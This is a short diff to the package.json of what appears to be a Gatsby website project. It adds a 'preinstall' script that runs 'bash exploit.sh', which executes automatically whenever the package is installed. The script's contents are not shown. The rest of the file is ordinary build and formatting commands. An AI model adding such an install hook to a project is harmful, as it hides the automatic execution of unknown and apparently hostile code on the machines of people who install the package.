@@ -27,6 +27,7 @@
   ],
   "license": "0BSD",
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "build": "gatsby build",
     "develop": "gatsby develop",
     "format": "prettier --write \"**/*.{js,jsx,ts,tsx,json,md}\"",
